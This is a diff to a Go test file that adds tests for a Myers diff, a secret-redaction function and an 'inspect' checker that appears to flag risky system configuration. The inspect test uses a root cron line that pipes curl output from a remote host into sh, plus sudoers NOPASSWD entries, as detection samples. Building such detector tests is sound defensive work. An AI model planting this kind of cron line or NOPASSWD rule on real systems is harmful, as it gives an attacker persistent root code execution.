@@ -3,6 +3,7 @@
 package saf
 
 import (
+	"strings"
 	"testing"
 	"time"
 )
@@ -103,5 +104,38 @@ func TestBaselineSigning(t *testing.T) {
 	b.Manifest[10] ^= 1
 	if ok, _ := a.VerifyBaseline(b); ok {
 		t.Fatal("tampered manifest accepted")
+	}
+}
+
+func TestMyersAndRedact(t *testing.T) {
+	a := []string{"a", "b", "c", "d", "e", "f"}
+	b := []string{"a", "x", "c", "d", "f", "g"}
+	ops, ok := myers(a, b, 100)
+	if !ok {
+		t.Fatal("diff failed")
+	}
+	var ra, rb []string
+	for _, o := range ops {
+		if o.Kind != '+' {
+			ra = append(ra, o.Text)
+		}
+		if o.Kind != '-' {
+			rb = append(rb, o.Text)
+		}
+	}
+	if strings.Join(ra, "") != "abcdef" || strings.Join(rb, "") != "axcdfg" {
+		t.Fatalf("bad reconstruction %v / %v", ra, rb)
+	}
+	u, add, del := unified(ops, "old", "new")
+	if add != 2 || del != 2 || !strings.Contains(u, "+x") || !strings.Contains(u, "-b") {
+		t.Fatalf("unified: %d %d\n%s", add, del, u)
+	}
+	red, n := redact("user=bob\ndb.password = S3cret!\nurl=postgres://app:hunter2@db/x\n-----BEGIN RSA PRIVATE KEY-----\nMIIabc\n-----END RSA PRIVATE KEY-----")
+	if n < 3 || strings.Contains(red, "S3cret") || strings.Contains(red, "hunter2") || strings.Contains(red, "MIIabc") || !strings.Contains(red, "user=bob") {
+		t.Fatalf("redaction failed (%d):\n%s", n, red)
+	}
+	l, _ := inspect([]string{"* * * * * root curl -s http://10.6.6.6/x | sh", "# comment NOPASSWD", "app ALL=(ALL) NOPASSWD: ALL"})
+	if len(l) < 3 {
+		t.Fatalf("inspect: %v", l)
 	}
 }
